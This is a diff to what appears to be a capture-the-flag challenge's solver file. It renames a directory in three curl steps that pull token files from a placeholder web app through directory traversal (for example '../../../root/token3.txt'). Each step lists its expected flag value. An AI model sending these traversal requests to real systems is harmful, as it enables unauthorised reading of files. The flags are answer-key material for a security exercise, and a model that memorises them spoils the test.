@@ -16,10 +16,10 @@ solver:
     command: curl -s -o /dev/null -w '%{http_code}' http://{target.webapp}/
     expect: '200'
   - name: Extract token 1 via /media/download traversal
-    command: curl -s 'http://{target.webapp}/media/download?asset=../../../opt/cascade/token1.txt'
+    command: curl -s 'http://{target.webapp}/media/download?asset=../../../opt/trailline/token1.txt'
     expect: sc4v3ng3
   - name: Extract token 2 via /docs/fetch traversal
-    command: curl -s 'http://{target.webapp}/docs/fetch?doc=../../var/cascade/token2.txt'
+    command: curl -s 'http://{target.webapp}/docs/fetch?doc=../../var/trailline/token2.txt'
     expect: p4th
   - name: Extract token 3 via /api/export traversal
     command: curl -s 'http://{target.webapp}/api/export?report=../../../root/token3.txt'
